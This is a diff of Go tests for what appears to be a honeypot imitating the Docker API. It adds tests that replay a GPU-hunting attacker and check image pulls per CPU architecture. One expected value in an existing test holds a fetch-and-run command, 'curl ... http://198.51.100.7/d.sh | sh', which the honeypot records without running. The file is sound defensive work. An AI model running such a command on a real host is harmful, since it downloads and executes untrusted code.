@@ -6,6 +6,7 @@ import (
 	"maps"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"strconv"
 	"strings"
 	"sync"
@@ -225,8 +226,10 @@ func TestCreateEscape(t *testing.T) {
 		t.Errorf("second start = %d", s.Code)
 	}
 	runs := rec.all()
-	if want := "docker-start|root|export K='v 1'; curl -fsSL http://198.51.100.7/d.sh | sh"; len(runs) != 2 || runs[0] != "docker-create|root|" || runs[1] != want {
-		t.Errorf("runs = %q, want create then %q", runs, want)
+	// The create of the missing image is recorded too, though it fails.
+	if want := "docker-start|root|export K='v 1'; curl -fsSL http://198.51.100.7/d.sh | sh"; len(runs) != 3 ||
+		runs[0] != "docker-create|root|" || runs[1] != "docker-create|root|" || runs[2] != want {
+		t.Errorf("runs = %q, want two creates then %q", runs, want)
 	}
 	// Detached, its command runs on, as a miner's would.
 	var cs []containerSummary
@@ -515,5 +518,67 @@ func TestPullNamesImage(t *testing.T) {
 	resp = pull("fromImage=Kazutod%2FTene&tag=ten")
 	if resp.Status != http.StatusBadRequest || len(resp.Packages) != 0 || !strings.Contains(string(resp.Body), "invalid reference format") {
 		t.Errorf("bad pull: status=%d packages=%q body=%s", resp.Status, resp.Packages, resp.Body)
+	}
+}
+
+// TestGPUWithoutToolkit replays a GPU hunter: on a host without the NVIDIA
+// container toolkit the container is created, but starting it fails as
+// dockerd fails, and its command is recorded without running.
+func TestGPUWithoutToolkit(t *testing.T) {
+	a, rec := testApp(), &recorder{}
+	body := `{"Image":"alpine","Cmd":["nvidia-smi","-L"],"HostConfig":{"DeviceRequests":[{"Count":-1,"Capabilities":[["gpu"]]}]}}`
+	r := do(a, rec, http.MethodPost, "/containers/create?name=g1", body)
+	if r.Code != http.StatusCreated {
+		t.Fatalf("create = %d %q", r.Code, r.Body.String())
+	}
+	s := do(a, rec, http.MethodPost, "/containers/g1/start", "")
+	if want := `{"message":"could not select device driver \"\" with capabilities: [[gpu]]"}`; s.Code != http.StatusInternalServerError ||
+		strings.TrimSpace(s.Body.String()) != want {
+		t.Errorf("start = %d %q, want 500 %s", s.Code, s.Body.String(), want)
+	}
+	for _, run := range rec.all() {
+		if strings.Contains(run, "ran:") || (strings.HasPrefix(run, "docker-start") && run != "docker-start|root|") {
+			t.Errorf("GPU container ran its command: %q", run)
+		}
+	}
+	// With the toolkit installed, it starts.
+	a.Runtimes = []string{"nvidia"}
+	if s := do(a, rec, http.MethodPost, "/containers/g1/start", ""); s.Code != http.StatusNoContent {
+		t.Errorf("start with toolkit = %d %q", s.Code, s.Body.String())
+	}
+}
+
+// TestPullPlatform checks that a host outside amd64 and arm64 pulls only
+// images published for it, failing others as dockerd does.
+func TestPullPlatform(t *testing.T) {
+	for _, tc := range []struct {
+		arch, ref string
+		ok        bool
+		platform  string
+	}{
+		{"x86_64", "nvidia/cuda:12.2.0-runtime-ubuntu22.04", true, "linux/amd64"},
+		{"aarch64", "nvidia/cuda:12.2.0-runtime-ubuntu22.04", true, "linux/arm64/v8"},
+		{"riscv64", "busybox:latest", true, "linux/riscv64"},
+		{"riscv64", "nvidia/cuda:12.2.0-runtime-ubuntu22.04", false, "linux/riscv64"},
+		{"riscv64", "ghcr.io/busybox:latest", false, "linux/riscv64"},
+		{"loongarch64", "busybox:latest", false, "linux/loong64"},
+		{"loongarch64", "alpine:latest", true, "linux/loong64"}, // the persona's own image
+	} {
+		a := testApp()
+		a.Arch = tc.arch
+		if got := a.platform(); got != tc.platform {
+			t.Errorf("%s platform = %q, want %q", tc.arch, got, tc.platform)
+		}
+		repo, tag, _ := strings.Cut(tc.ref, ":")
+		r := do(a, &recorder{}, http.MethodPost, "/images/create?fromImage="+url.QueryEscape(repo)+"&tag="+tag, "")
+		failed := strings.Contains(r.Body.String(), `"error":"no matching manifest for `+tc.platform+` in the manifest list entries"`)
+		if r.Code != http.StatusOK || failed == tc.ok {
+			t.Errorf("%s pull %s = %d %q, want ok=%v", tc.arch, tc.ref, r.Code, r.Body.String(), tc.ok)
+		}
+		if !tc.ok {
+			if c := do(a, &recorder{}, http.MethodPost, "/containers/create", `{"Image":"`+tc.ref+`"}`); c.Code != http.StatusNotFound {
+				t.Errorf("%s create from failed pull %s = %d", tc.arch, tc.ref, c.Code)
+			}
+		}
 	}
 }
